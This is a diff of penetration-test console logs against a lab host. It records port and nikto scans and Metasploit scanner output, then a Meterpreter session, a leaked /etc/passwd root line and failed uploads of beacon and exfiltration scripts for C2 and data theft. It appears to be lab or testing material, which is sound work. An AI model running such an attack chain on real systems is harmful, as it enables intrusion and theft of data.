@@ -13,30 +13,60 @@ open ports found: 14
 6697/tcp  open  ircs-u
 8067/tcp  open  infi-async
 8080/tcp  open  http-proxy
-57425/tcp open  unknown
+58593/tcp open  unknown
 === 4.2 web enumeration ===
 nikto rc=0
-nikto findings: 0
+nikto findings: 32
++ Target Host: 192.168.56.20
++ Target Port: 80
++ GET /: Directory indexing found. See: CWE-548: 
++ OPTIONS OPTIONS: Allowed HTTP Methods: OPTIONS, GET, HEAD, POST .
++ GET /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy: 
++ GET /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP: 
++ GET /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options: 
++ GET /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy: 
++ GET /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security: 
++ HEAD Apache/2.4.7 appears to be outdated (current is at least 2.4.68).
++ GET /./: Directory indexing found. See: CWE-548: 
++ GET /./: Appending '/./' to a directory allows indexing.
 === 4.3 vulnerability scan with auxiliary modules ===
-resource (/tmp/p4/scan.rc)> use auxiliary/scanner/ftp/anonymous
-[-] Failed to load module: auxiliary/scanner/ftp/anonymous
-=== 4.4 initial foothold ===
-[*] Exploit completed, but no session was created.
-[*] Sending stage (1079144 bytes) to 192.168.56.20
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:45412) at 2026-12-26 08:15:08 -0500
+[+] 192.168.56.20         - 192.168.56.20:22 - TCP OPEN
+[+] 192.168.56.20         - 192.168.56.20:80 - TCP OPEN
+[+] 192.168.56.20         - 192.168.56.20:8080 - TCP OPEN
+[+] 192.168.56.20         - 192.168.56.20:445 - TCP OPEN
+[+] 192.168.56.20         - 192.168.56.20:21 - TCP OPEN
+[*] 192.168.56.20:445     - SMB Detected (versions: 1, 2, 3) (preferred dialect: SMB 3.1.1) (compression capabilities: ) (encryption capabilities: AES-128-CCM) (signatures: optional) (guid: {6e756275-7574-0000-0000-000000000000}) (authentication domain: UBUNTU)
+[+] 192.168.56.20:445     -   Host is running Version 6.1.0 (unknown OS)
+[*] 192.168.56.20:445     -   SMB signing is not required
+[+] 192.168.56.20:80 Apache/2.4.7 (Ubuntu)
+[*] 192.168.56.20 - SSH server version: SSH-2.0-OpenSSH_6.6.1p1 Ubuntu-2ubuntu2.13
+  encryption.compression   zlib@openssh.com
+  encryption.encryption    aes128-gcm@openssh.com
+  encryption.encryption    aes256-gcm@openssh.com
+  encryption.encryption    chacha20-poly1305@openssh.com
+  encryption.hmac          hmac-md5-etm@openssh.com
+  encryption.hmac          hmac-sha1-etm@openssh.com
+  encryption.hmac          umac-64-etm@openssh.com
+  encryption.hmac          umac-128-etm@openssh.com
+  encryption.hmac          hmac-sha2-256-etm@openssh.com
+  encryption.hmac          hmac-sha2-512-etm@openssh.com
+  encryption.hmac          hmac-ripemd160-etm@openssh.com
+  encryption.hmac          hmac-sha1-96-etm@openssh.com
+  encryption.hmac          hmac-md5-96-etm@openssh.com
+  encryption.hmac          umac-64@openssh.com
+  encryption.hmac          umac-128@openssh.com
+=== 4.4 to 4.7 foothold, post exploitation, C2 and exfiltration in one console ===
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:40579) at 2026-12-26 11:57:40 -0500
+root:x:0:0:root:/root:/bin/bash
+resource (/tmp/p4/chain.rc)> sessions -i 1 -c "upload /tmp/p4/beacon.sh /tmp/beacon.sh"
+[*] Running 'upload /tmp/p4/beacon.sh /tmp/beacon.sh' on meterpreter session 1 (192.168.56.20)
+/bin/sh: 1: upload: not found
+resource (/tmp/p4/chain.rc)> sessions -i 1 -c "upload /tmp/p4/exfil.sh /tmp/exfil.sh"
+[*] Running 'upload /tmp/p4/exfil.sh /tmp/exfil.sh' on meterpreter session 1 (192.168.56.20)
+/bin/sh: 1: upload: not found
 foothold sessions: 1
-=== 4.5 post exploitation ===
-resource (/tmp/p4/post.rc)> sessions -l
-Active sessions
-No active sessions.
-=== 4.6 persistent C2 channel ===
-[*] 192.168.56.20:6697 - Sending IRC backdoor command
-[*] Exploit completed, but no session was created.
-beacon connections observed on the attacker:
+beacon connections observed on the attacker: 0
 0
-beacon file on the attacker: 0 bytes
-=== 4.7 exfiltration simulation ===
-[*] 192.168.56.20:6697 - Sending IRC backdoor command
-[*] Exploit completed, but no session was created.
-received on the attacker: 0 bytes
+beacon bytes on the attacker: 0
+exfil bytes received on the attacker: 0
 === END PART 4 ===
